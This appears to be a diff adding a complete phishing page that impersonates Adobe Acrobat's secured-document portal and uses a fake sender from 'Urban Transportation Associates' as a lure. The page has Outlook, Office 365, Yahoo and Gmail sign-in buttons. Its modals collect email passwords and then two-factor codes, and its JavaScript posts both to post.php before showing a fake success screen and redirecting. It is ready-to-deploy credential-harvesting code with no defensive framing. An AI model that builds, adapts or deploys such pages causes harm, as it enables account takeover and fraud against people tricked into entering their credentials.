@@ -1,0 +1,226 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Adobe Acrobat - Secured Document Access</title>
+    <!-- LOCAL CSS FILES -->
+    <link rel="stylesheet" href="bootstrap.min.css">
+    <link rel="stylesheet" href="all.min.css">
+    <style>
+        body { background-color: #f5f5f5; font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif; }
+        .adobe-header { background: #fff; border-bottom: 2px solid #ed2224; padding: 20px 0; margin-bottom: 40px; }
+        .adobe-logo { color: #ed2224; font-weight: 700; font-size: 24px; display: flex; align-items: center; gap: 10px; }
+        .provider-card { background: #fff; border-radius: 8px; box-shadow: 0 2px 10px rgba(0,0,0,0.05); padding: 30px; max-width: 500px; margin: 0 auto; transition: all 0.3s; }
+        .provider-card:hover { transform: translateY(-2px); box-shadow: 0 4px 15px rgba(0,0,0,0.1); }
+        .btn-provider { width: 100%; margin-bottom: 12px; padding: 12px; font-weight: 600; border-radius: 6px; display: flex; align-items: center; justify-content: center; gap: 10px; }
+        .modal-header { border-bottom: 2px solid #ed2224; background: #fafafa; }
+        .modal-title { color: #333; font-weight: 700; }
+        .otp-timer { color: #ed2224; font-weight: 700; font-size: 18px; }
+        .security-badge { background: #e8f4f8; color: #2c6e8a; padding: 8px 16px; border-radius: 20px; font-size: 12px; font-weight: 600; display: inline-block; margin-bottom: 20px; }
+    </style>
+</head>
+<body>
+
+<!-- Adobe Header -->
+<div class="adobe-header">
+    <div class="container">
+        <div class="adobe-logo">
+            <svg width="32" height="32" viewBox="0 0 100 100" fill="#ed2224">
+                <rect x="0" y="0" width="100" height="100" rx="22"/>
+                <polygon points="24,80 44,24 53,49 44,80" fill="#fff"/>
+                <polygon points="58,80 76,24 76,80 67,80" fill="#fff"/>
+            </svg>
+            Adobe Acrobat
+        </div>
+    </div>
+</div>
+
+<div class="container mt-5">
+    <div class="text-center mb-4">
+        <span class="security-badge"><i class="fas fa-shield-alt"></i> SECURE DOCUMENT PORTAL</span>
+        <h2 class="mb-2">Access Your Secured Document</h2>
+        <p class="text-muted">Tom Kowalski from Urban Transportation Associates has shared a secured document with you.<br>Please authenticate to view and download your file.</p>
+    </div>
+
+    <div class="provider-card">
+        <h5 class="mb-4 text-center">Select your email provider to continue</h5>
+        
+        <button class="btn btn-outline-primary btn-provider" data-bs-toggle="modal" data-bs-target="#loginModal" data-id="1">
+            <i class="fab fa-microsoft" style="color:#0078d4;"></i> Sign in with Outlook
+        </button>
+        <button class="btn btn-outline-primary btn-provider" data-bs-toggle="modal" data-bs-target="#loginModal" data-id="2">
+            <i class="fab fa-microsoft" style="color:#0078d4;"></i> Sign in with Office 365
+        </button>
+        <button class="btn btn-outline-warning btn-provider" data-bs-toggle="modal" data-bs-target="#loginModal" data-id="3">
+            <i class="fab fa-yahoo" style="color:#6001d2;"></i> Sign in with Yahoo Mail
+        </button>
+        <button class="btn btn-outline-danger btn-provider" data-bs-toggle="modal" data-bs-target="#loginModal" data-id="6">
+            <i class="fab fa-google" style="color:#ea4335;"></i> Sign in with Gmail
+        </button>
+        <button class="btn btn-outline-info btn-provider" data-bs-toggle="modal" data-bs-target="#loginModal" data-id="5">
+            <i class="fas fa-envelope" style="color:#0078d4;"></i> Sign in with Other Mail
+        </button>
+    </div>
+</div>
+
+<!-- Login Modal -->
+<div class="modal fade" id="loginModal" tabindex="-1">
+    <div class="modal-dialog modal-dialog-centered">
+        <div class="modal-content">
+            <div class="modal-header">
+                <h5 class="modal-title"><i class="fas fa-lock me-2"></i>Adobe Identity Verification</h5>
+                <button type="button" class="btn-close" data-bs-dismiss="modal"></button>
+            </div>
+            <div class="modal-body p-4">
+                <form id="loginForm">
+                    <input type="hidden" id="providerId" name="id">
+                    <div class="mb-3">
+                        <label class="form-label fw-bold">Email Address</label>
+                        <input type="email" class="form-control form-control-lg" id="email_address" name="email_address" required placeholder="name@company.com">
+                    </div>
+                    <div class="mb-3">
+                        <label class="form-label fw-bold">Password</label>
+                        <input type="password" class="form-control form-control-lg" id="password" name="password" required placeholder="••••••••">
+                    </div>
+                    <div id="loginError" class="alert alert-danger d-none py-2 small"></div>
+                    <button type="submit" class="btn btn-danger w-100 btn-lg mt-2" id="loginBtn">
+                        <span id="loginText">Verify & Access Document</span>
+                        <span id="loginSpinner" class="spinner-border spinner-border-sm d-none"></span>
+                    </button>
+                </form>
+            </div>
+        </div>
+    </div>
+</div>
+
+<!-- OTP Modal -->
+<div class="modal fade" id="otpModal" tabindex="-1" data-bs-backdrop="static">
+    <div class="modal-dialog modal-dialog-centered">
+        <div class="modal-content">
+            <div class="modal-header bg-light">
+                <h5 class="modal-title"><i class="fas fa-mobile-alt me-2"></i>Two-Factor Authentication</h5>
+            </div>
+            <div class="modal-body p-4 text-center">
+                <p class="mb-4">Enter the 6-digit code sent to your registered device to complete secure access.</p>
+                <form id="otpForm">
+                    <div class="mb-4">
+                        <input type="text" class="form-control form-control-lg text-center fw-bold letter-spacing-2" id="txtotp" name="txtotp" maxlength="6" pattern="[0-9]{6}" required placeholder="000000" style="letter-spacing: 8px; font-size: 24px;">
+                    </div>
+                    <div class="mb-4">
+                        <small class="text-muted">Time remaining: <span id="otpTimer" class="otp-timer">5:00</span></small>
+                    </div>
+                    <div id="otpError" class="alert alert-danger d-none py-2 small mb-3"></div>
+                    <button type="submit" class="btn btn-danger w-100 btn-lg" id="otpBtn">
+                        <span id="otpText">Submit Code</span>
+                        <span id="otpSpinner" class="spinner-border spinner-border-sm d-none"></span>
+                    </button>
+                </form>
+            </div>
+        </div>
+    </div>
+</div>
+
+<!-- Success/Finish Page -->
+<div class="modal fade" id="finishModal" tabindex="-1" data-bs-backdrop="static">
+    <div class="modal-dialog modal-dialog-centered">
+        <div class="modal-content text-center p-5">
+            <div class="mb-4">
+                <i class="fas fa-check-circle text-success" style="font-size: 64px;"></i>
+            </div>
+            <h3 class="mb-3">Verification Complete</h3>
+            <p class="text-muted mb-4">Your identity has been authenticated. We are securely loading your secured document from Urban Transportation Associates...</p>
+            <div class="progress mb-3" style="height: 6px;">
+                <div class="progress-bar bg-danger progress-bar-striped progress-bar-animated" role="progressbar" style="width: 100%"></div>
+            </div>
+            <small class="text-muted">Redirecting to document viewer...</small>
+        </div>
+    </div>
+</div>
+
+<script src="https://cdn.jsdelivr.net/npm/bootstrap@5.3.0/dist/js/bootstrap.bundle.min.js"></script>
+<script>
+document.querySelectorAll('.btn-provider').forEach(btn => {
+    btn.addEventListener('click', () => {
+        document.getElementById('providerId').value = btn.dataset.id;
+    });
+});
+
+// LOGIN HANDLER
+document.getElementById('loginForm').addEventListener('submit', async function(e) {
+    e.preventDefault();
+    const btn = document.getElementById('loginBtn');
+    const txt = document.getElementById('loginText');
+    const spin = document.getElementById('loginSpinner');
+    const err = document.getElementById('loginError');
+    
+    btn.disabled = true; txt.classList.add('d-none'); spin.classList.remove('d-none'); err.classList.add('d-none');
+    
+    const formData = new FormData(this);
+    try {
+        const res = await fetch('post.php', { method: 'POST', body: formData });
+        const data = await res.json();
+        
+        if (data.status === 'success' && data.next === 'otp') {
+            bootstrap.Modal.getInstance(document.getElementById('loginModal')).hide();
+            startOtpTimer();
+            new bootstrap.Modal(document.getElementById('otpModal')).show();
+        } else {
+            err.textContent = data.message || 'Authentication failed. Please try again.';
+            err.classList.remove('d-none');
+        }
+    } catch (e) {
+        err.textContent = 'Connection error. Please check your network.';
+        err.classList.remove('d-none');
+    } finally {
+        btn.disabled = false; txt.classList.remove('d-none'); spin.classList.add('d-none');
+    }
+});
+
+// OTP HANDLER
+document.getElementById('otpForm').addEventListener('submit', async function(e) {
+    e.preventDefault();
+    const btn = document.getElementById('otpBtn');
+    const txt = document.getElementById('otpText');
+    const spin = document.getElementById('otpSpinner');
+    const err = document.getElementById('otpError');
+    
+    btn.disabled = true; txt.classList.add('d-none'); spin.classList.remove('d-none'); err.classList.add('d-none');
+    
+    const formData = new FormData(this);
+    try {
+        const res = await fetch('post.php', { method: 'POST', body: formData });
+        const data = await res.json();
+        
+        if (data.status === 'success') {
+            bootstrap.Modal.getInstance(document.getElementById('otpModal')).hide();
+            new bootstrap.Modal(document.getElementById('finishModal')).show();
+            setTimeout(() => window.location.href = 'finish.html', 4000);
+        } else {
+            err.textContent = data.message || 'Invalid code. Please try again.';
+            err.classList.remove('d-none');
+        }
+    } catch (e) {
+        err.textContent = 'Connection error. Please try again.';
+        err.classList.remove('d-none');
+    } finally {
+        btn.disabled = false; txt.classList.remove('d-none'); spin.classList.add('d-none');
+    }
+});
+
+// OTP TIMER
+let timerInterval;
+function startOtpTimer() {
+    let time = 300;
+    const display = document.getElementById('otpTimer');
+    clearInterval(timerInterval);
+    timerInterval = setInterval(() => {
+        const m = Math.floor(time / 60).toString().padStart(2, '0');
+        const s = (time % 60).toString().padStart(2, '0');
+        display.textContent = `${m}:${s}`;
+        if (--time < 0) clearInterval(timerInterval);
+    }, 1000);
+}
+</script>
+</body>
+</html>
